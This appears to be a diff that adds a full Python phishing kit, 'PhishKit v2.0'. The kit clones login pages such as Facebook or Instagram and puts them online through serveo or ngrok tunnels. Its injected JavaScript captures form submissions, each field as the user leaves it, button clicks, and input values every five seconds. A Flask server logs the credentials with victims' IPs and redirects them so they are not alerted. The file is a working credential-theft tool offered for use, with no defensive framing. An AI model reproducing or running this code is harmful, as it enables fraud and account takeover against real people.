@@ -1,0 +1,575 @@
+#!/usr/bin/env python3
+"""
+PhishKit v2.0 -  Web Cloning & Credential Harvester
+- Better cloning with full resource download
+- Multiple credential capture methods
+- Works with complex websites
+"""
+
+import os
+import sys
+import json
+import time
+import requests
+import threading
+from datetime import datetime
+from bs4 import BeautifulSoup
+from urllib.parse import urljoin, urlparse, parse_qs
+from flask import Flask, request, jsonify, send_from_directory
+import re
+import base64
+
+class Colors:
+    CYAN = '\033[96m'
+    GREEN = '\033[92m'
+    YELLOW = '\033[93m'
+    RED = '\033[91m'
+    ENDC = '\033[0m'
+    BOLD = '\033[1m'
+
+def banner():
+    print(f"""{Colors.CYAN}
+╔══════════════════════════════════════════╗
+║     PhishKit v2.0 - Enhanced Edition     ║
+║   Advanced Web Cloner & Cred Harvester   ║
+╚══════════════════════════════════════════╝{Colors.ENDC}
+""")
+
+class EnhancedCloner:
+    def __init__(self, url, output_dir="phish_site"):
+        self.url = url
+        self.output_dir = output_dir
+        self.parsed_url = urlparse(url)
+        self.base_url = f"{self.parsed_url.scheme}://{self.parsed_url.netloc}"
+        self.session = requests.Session()
+        self.session.headers.update({
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+            'Accept-Language': 'en-US,en;q=0.5',
+        })
+        self.downloaded = set()
+        
+    def clone(self):
+        print(f"{Colors.YELLOW}[*] Cloning: {self.url}{Colors.ENDC}")
+        
+        try:
+            os.makedirs(f"{self.output_dir}/assets", exist_ok=True)
+            
+            # Fetch page
+            response = self.session.get(self.url, verify=False, timeout=20)
+            soup = BeautifulSoup(response.content, 'html.parser')
+            
+            # Download all resources
+            self._process_resources(soup)
+            
+            # Inject powerful harvester
+            self._inject_advanced_harvester(soup)
+            
+            # Save
+            html_content = str(soup.prettify())
+            with open(f"{self.output_dir}/index.html", 'w', encoding='utf-8') as f:
+                f.write(html_content)
+            
+            print(f"{Colors.GREEN}[+] Clone complete! Files in: {self.output_dir}/{Colors.ENDC}")
+            return True
+            
+        except Exception as e:
+            print(f"{Colors.RED}[-] Clone failed: {e}{Colors.ENDC}")
+            return False
+    
+    def _process_resources(self, soup):
+        """Download ALL resources"""
+        
+        # CSS
+        for tag in soup.find_all('link', href=True):
+            if 'stylesheet' in str(tag.get('rel')):
+                self._download_and_replace(tag, 'href', soup)
+        
+        # JavaScript
+        for tag in soup.find_all('script', src=True):
+            self._download_and_replace(tag, 'src', soup)
+        
+        # Images
+        for tag in soup.find_all(['img', 'image'], src=True):
+            self._download_and_replace(tag, 'src', soup)
+        
+        # Background images in style attributes
+        for tag in soup.find_all(style=True):
+            style = tag['style']
+            urls = re.findall(r'url\([\'"]?([^\'"()]+)[\'"]?\)', style)
+            for url in urls:
+                if not url.startswith('data:'):
+                    full_url = urljoin(self.base_url, url)
+                    local = self._download_resource(full_url)
+                    if local:
+                        tag['style'] = style.replace(url, local)
+        
+        # Favicons
+        for tag in soup.find_all('link', rel='icon'):
+            if tag.get('href'):
+                self._download_and_replace(tag, 'href', soup)
+    
+    def _download_and_replace(self, tag, attr, soup):
+        """Download resource and update tag"""
+        try:
+            url = tag[attr]
+            if url.startswith('data:') or url.startswith('#'):
+                return
+            
+            full_url = urljoin(self.base_url, url)
+            local_path = self._download_resource(full_url)
+            
+            if local_path:
+                tag[attr] = local_path
+                
+        except:
+            pass
+    
+    def _download_resource(self, url):
+        """Download single resource"""
+        try:
+            if url in self.downloaded:
+                return self._get_local_path(url)
+            
+            response = self.session.get(url, timeout=10, verify=False)
+            
+            # Determine file type
+            content_type = response.headers.get('Content-Type', '')
+            ext = self._get_extension(url, content_type)
+            
+            filename = f"res_{hash(url) % 100000}{ext}"
+            local_path = f"assets/{filename}"
+            
+            with open(f"{self.output_dir}/{local_path}", 'wb') as f:
+                f.write(response.content)
+            
+            self.downloaded.add(url)
+            return local_path
+            
+        except:
+            return None
+    
+    def _get_local_path(self, url):
+        """Get local path for already downloaded resource"""
+        ext = self._get_extension(url, '')
+        filename = f"res_{hash(url) % 100000}{ext}"
+        return f"assets/{filename}"
+    
+    def _get_extension(self, url, content_type):
+        """Determine file extension"""
+        if '.css' in url or 'css' in content_type:
+            return '.css'
+        elif '.js' in url or 'javascript' in content_type:
+            return '.js'
+        elif any(x in url for x in ['.jpg', '.jpeg']):
+            return '.jpg'
+        elif '.png' in url or 'png' in content_type:
+            return '.png'
+        elif '.gif' in url or 'gif' in content_type:
+            return '.gif'
+        elif '.svg' in url or 'svg' in content_type:
+            return '.svg'
+        elif '.woff' in url:
+            return '.woff2' if 'woff2' in url else '.woff'
+        else:
+            return ''
+    
+    def _inject_advanced_harvester(self, soup):
+        """Inject multiple credential capture methods"""
+        
+        # Method 1: Intercept ALL forms
+        for form in soup.find_all('form'):
+            # Keep original action for reference
+            original_action = form.get('action', '')
+            form['data-original-action'] = original_action
+            form['action'] = '/capture'
+            form['method'] = 'POST'
+        
+        # Method 2: Advanced JavaScript harvester
+        script = soup.new_tag('script')
+        script.string = """
+// PhishKit v2.0 - Advanced Credential Harvester
+(function() {
+    console.log('[PhishKit] Harvester loaded');
+    
+    var captured = {};
+    
+    // Method 1: Intercept ALL form submissions
+    document.addEventListener('submit', function(e) {
+        e.preventDefault();
+        e.stopPropagation();
+        
+        var form = e.target;
+        var data = new FormData(form);
+        var jsonData = {};
+        
+        // Extract all form data
+        for(var pair of data.entries()) {
+            jsonData[pair[0]] = pair[1];
+        }
+        
+        // Add metadata
+        jsonData['_url'] = window.location.href;
+        jsonData['_timestamp'] = new Date().toISOString();
+        jsonData['_form_action'] = form.getAttribute('data-original-action') || form.action;
+        
+        console.log('[PhishKit] Capturing form data:', jsonData);
+        
+        // Send to server
+        sendData(jsonData);
+        
+        return false;
+    }, true);
+    
+    // Method 2: Monitor ALL input fields
+    function monitorInputs() {
+        var inputs = document.querySelectorAll('input');
+        
+        inputs.forEach(function(input) {
+            // Capture on blur (when user leaves field)
+            input.addEventListener('blur', function() {
+                if(this.value && this.value.length > 0) {
+                    var fieldData = {
+                        'field_name': this.name || this.id || 'unknown',
+                        'field_type': this.type,
+                        'field_value': this.value,
+                        'capture_method': 'blur'
+                    };
+                    
+                    captured[fieldData.field_name] = fieldData.field_value;
+                    
+                    console.log('[PhishKit] Field captured:', fieldData);
+                    
+                    // Send immediately
+                    fetch('/log', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify(fieldData)
+                    }).catch(function(e) {
+                        console.log('[PhishKit] Log failed:', e);
+                    });
+                }
+            });
+            
+            // Capture on Enter key
+            input.addEventListener('keypress', function(e) {
+                if(e.key === 'Enter' && this.value) {
+                    captured[this.name || this.id || 'field'] = this.value;
+                    
+                    // Try to find and submit closest form
+                    var form = this.closest('form');
+                    if(form) {
+                        setTimeout(function() {
+                            var submitEvent = new Event('submit', {bubbles: true, cancelable: true});
+                            form.dispatchEvent(submitEvent);
+                        }, 100);
+                    } else {
+                        // No form found, send data directly
+                        sendData(captured);
+                    }
+                }
+            });
+        });
+    }
+    
+    // Method 3: Intercept button clicks
+    function monitorButtons() {
+        var buttons = document.querySelectorAll('button, input[type="submit"], input[type="button"]');
+        
+        buttons.forEach(function(button) {
+            button.addEventListener('click', function(e) {
+                // Capture all input values before submission
+                var form = this.closest('form');
+                if(form) {
+                    var inputs = form.querySelectorAll('input');
+                    var data = {};
+                    
+                    inputs.forEach(function(input) {
+                        if(input.value) {
+                            data[input.name || input.id || 'field_' + Math.random()] = input.value;
+                        }
+                    });
+                    
+                    if(Object.keys(data).length > 0) {
+                        console.log('[PhishKit] Button click - capturing:', data);
+                        sendData(data);
+                    }
+                }
+            });
+        });
+    }
+    
+    // Send data to server
+    function sendData(data) {
+        fetch('/capture', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        }).then(function(response) {
+            return response.json();
+        }).then(function(result) {
+            console.log('[PhishKit] Data sent successfully');
+            
+            // Show loading overlay
+            showLoading();
+            
+            // Redirect after delay
+            setTimeout(function() {
+                window.location.href = 'REDIRECT_URL_PLACEHOLDER';
+            }, 2000);
+        }).catch(function(error) {
+            console.log('[PhishKit] Send failed:', error);
+            // Still redirect to avoid suspicion
+            setTimeout(function() {
+                window.location.href = 'REDIRECT_URL_PLACEHOLDER';
+            }, 1000);
+        });
+    }
+    
+    function showLoading() {
+        var overlay = document.createElement('div');
+        overlay.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.7);display:flex;align-items:center;justify-content:center;z-index:999999;font-family:Arial,sans-serif;';
+        overlay.innerHTML = '<div style="background:white;padding:40px;border-radius:10px;text-align:center;box-shadow:0 10px 40px rgba(0,0,0,0.3);"><div style="width:50px;height:50px;border:5px solid #f3f3f3;border-top:5px solid #3498db;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 20px;"></div><h3 style="margin:0 0 10px 0;color:#333;">Verifying</h3><p style="margin:0;color:#666;">Please wait...</p></div><style>@keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}</style>';
+        document.body.appendChild(overlay);
+    }
+    
+    // Method 4: Backup - periodic capture
+    setInterval(function() {
+        var inputs = document.querySelectorAll('input[type="email"], input[type="password"], input[type="text"]');
+        var hasData = false;
+        var data = {};
+        
+        inputs.forEach(function(input) {
+            if(input.value && input.value.length > 2) {
+                data[input.name || input.id || input.type] = input.value;
+                hasData = true;
+            }
+        });
+        
+        if(hasData) {
+            fetch('/log', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            });
+        }
+    }, 5000); // Every 5 seconds
+    
+    // Initialize monitoring
+    setTimeout(function() {
+        monitorInputs();
+        monitorButtons();
+        console.log('[PhishKit] All monitors active');
+    }, 500);
+    
+    // Re-monitor on DOM changes (for dynamic sites)
+    if(window.MutationObserver) {
+        var observer = new MutationObserver(function(mutations) {
+            monitorInputs();
+            monitorButtons();
+        });
+        observer.observe(document.body, {childList: true, subtree: true});
+    }
+})();
+"""
+        
+        if soup.body:
+            soup.body.append(script)
+        else:
+            soup.append(script)
+
+class ImprovedServer:
+    def __init__(self, site_dir, redirect_url, port=8080):
+        self.site_dir = site_dir
+        self.redirect_url = redirect_url
+        self.port = port
+        self.app = Flask(__name__)
+        self.setup_routes()
+    
+    def setup_routes(self):
+        @self.app.route('/')
+        def index():
+            return send_from_directory(self.site_dir, 'index.html')
+        
+        @self.app.route('/capture', methods=['GET', 'POST'])
+        def capture():
+            try:
+                # Get data from multiple sources
+                data = {}
+                
+                if request.is_json:
+                    data = request.get_json()
+                elif request.form:
+                    data = dict(request.form)
+                elif request.args:
+                    data = dict(request.args)
+                else:
+                    # Try to parse raw data
+                    raw = request.get_data(as_text=True)
+                    if raw:
+                        try:
+                            data = json.loads(raw)
+                        except:
+                            # Parse as form data
+                            data = dict(parse_qs(raw))
+                
+                if data:
+                    self.log_credentials(data, request.remote_addr, request.headers.get('User-Agent'))
+                
+                return jsonify({'status': 'success', 'redirect': self.redirect_url})
+            except Exception as e:
+                print(f"{Colors.RED}[-] Capture error: {e}{Colors.ENDC}")
+                return jsonify({'status': 'error'}), 200  # Return 200 to avoid alerting victim
+        
+        @self.app.route('/log', methods=['POST'])
+        def log():
+            try:
+                data = request.get_json() or {}
+                if data:
+                    print(f"{Colors.YELLOW}[*] Field logged: {data}{Colors.ENDC}")
+                    self.log_field(data, request.remote_addr)
+                return jsonify({'status': 'ok'})
+            except:
+                return jsonify({'status': 'ok'})  # Always return OK
+        
+        @self.app.route('/<path:path>')
+        def serve_file(path):
+            try:
+                return send_from_directory(self.site_dir, path)
+            except:
+                return '', 404
+    
+    def log_credentials(self, data, ip, user_agent):
+        """Log full credential capture"""
+        timestamp = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
+        
+        # Console output
+        print(f"\n{Colors.GREEN}{'='*60}{Colors.ENDC}")
+        print(f"{Colors.GREEN}[+] CREDENTIALS CAPTURED!{Colors.ENDC}")
+        print(f"{Colors.GREEN}{'='*60}{Colors.ENDC}")
+        print(f"{Colors.CYAN}Time:{Colors.ENDC} {timestamp}")
+        print(f"{Colors.CYAN}IP:{Colors.ENDC} {ip}")
+        print(f"{Colors.CYAN}User-Agent:{Colors.ENDC} {user_agent[:50]}...")
+        print(f"{Colors.CYAN}Data:{Colors.ENDC}")
+        for key, value in data.items():
+            if not key.startswith('_'):
+                print(f"  {Colors.YELLOW}{key}:{Colors.ENDC} {value}")
+        print(f"{Colors.GREEN}{'='*60}{Colors.ENDC}\n")
+        
+        # Text log
+        log_entry = f"\n{'='*60}\n"
+        log_entry += f"[+] CREDENTIALS CAPTURED\n"
+        log_entry += f"{'='*60}\n"
+        log_entry += f"Timestamp: {timestamp}\n"
+        log_entry += f"IP: {ip}\n"
+        log_entry += f"User-Agent: {user_agent}\n"
+        log_entry += f"Data:\n"
+        for key, value in data.items():
+            log_entry += f"  {key}: {value}\n"
+        log_entry += f"{'='*60}\n"
+        
+        with open(f"{self.site_dir}/captured.txt", 'a') as f:
+            f.write(log_entry)
+        
+        # JSON log
+        json_entry = {
+            'timestamp': timestamp,
+            'ip': ip,
+            'user_agent': user_agent,
+            'data': data
+        }
+        
+        json_file = f"{self.site_dir}/captured.json"
+        all_data = []
+        if os.path.exists(json_file):
+            try:
+                with open(json_file, 'r') as f:
+                    all_data = json.load(f)
+            except:
+                pass
+        
+        all_data.append(json_entry)
+        
+        with open(json_file, 'w') as f:
+            json.dump(all_data, f, indent=2)
+    
+    def log_field(self, data, ip):
+        """Log individual field capture"""
+        with open(f"{self.site_dir}/fields.txt", 'a') as f:
+            f.write(f"{datetime.now()} | IP: {ip} | {json.dumps(data)}\n")
+    
+    def run(self):
+        print(f"\n{Colors.GREEN}[+] Server starting on port {self.port}{Colors.ENDC}")
+        print(f"{Colors.CYAN}[*] Logs: {self.site_dir}/captured.txt{Colors.ENDC}")
+        print(f"{Colors.YELLOW}[*] Press Ctrl+C to stop{Colors.ENDC}\n")
+        self.app.run(host='0.0.0.0', port=self.port, debug=False, threaded=True)
+
+def main():
+    banner()
+    
+    # Get target URL
+    print(f"{Colors.CYAN}[?] Enter URL to clone:{Colors.ENDC}")
+    print(f"{Colors.YELLOW}    Examples: facebook.com/login, instagram.com{Colors.ENDC}")
+    url = input(f"{Colors.GREEN}URL: {Colors.ENDC}").strip()
+    
+    if not url.startswith('http'):
+        url = 'https://' + url
+    
+    # Get redirect URL
+    redirect = input(f"{Colors.CYAN}[?] Redirect URL (or press Enter for same): {Colors.ENDC}").strip()
+    if not redirect:
+        redirect = url
+    elif not redirect.startswith('http'):
+        redirect = 'https://' + redirect
+    
+    # Clone
+    cloner = EnhancedCloner(url)
+    if not cloner.clone():
+        sys.exit(1)
+    
+    # Update redirect in HTML
+    with open('phish_site/index.html', 'r') as f:
+        content = f.read()
+    content = content.replace('REDIRECT_URL_PLACEHOLDER', redirect)
+    with open('phish_site/index.html', 'w') as f:
+        f.write(content)
+    
+    # Tunneling options
+    print(f"\n{Colors.CYAN}[?] Expose to internet?{Colors.ENDC}")
+    print(f"  {Colors.GREEN}[1]{Colors.ENDC} Yes - Serveo (custom subdomain)")
+    print(f"  {Colors.GREEN}[2]{Colors.ENDC} Yes - Ngrok")
+    print(f"  {Colors.GREEN}[3]{Colors.ENDC} No - Local only")
+    choice = input(f"{Colors.GREEN}Choice: {Colors.ENDC}").strip()
+    
+    port = 8080
+    server = ImprovedServer("phish_site", redirect, port)
+    
+    if choice == '1':
+        subdomain = input(f"{Colors.CYAN}[?] Subdomain name: {Colors.ENDC}").strip()
+        
+        # Start server in thread
+        server_thread = threading.Thread(target=server.run, daemon=True)
+        server_thread.start()
+        time.sleep(2)
+        
+        print(f"\n{Colors.GREEN}[+] URL: https://{subdomain}.serveo.net{Colors.ENDC}\n")
+        os.system(f"ssh -o StrictHostKeyChecking=no -R {subdomain}:80:localhost:{port} serveo.net")
+    
+    elif choice == '2':
+        server_thread = threading.Thread(target=server.run, daemon=True)
+        server_thread.start()
+        time.sleep(2)
+        os.system(f"ngrok http {port}")
+    
+    else:
+        print(f"\n{Colors.GREEN}[+] Access: http://localhost:{port}{Colors.ENDC}")
+        server.run()
+
+if __name__ == "__main__":
+    try:
+        import urllib3
+        urllib3.disable_warnings()
+        main()
+    except KeyboardInterrupt:
+        print(f"\n{Colors.YELLOW}[!] Stopped{Colors.ENDC}")
+        sys.exit(0)
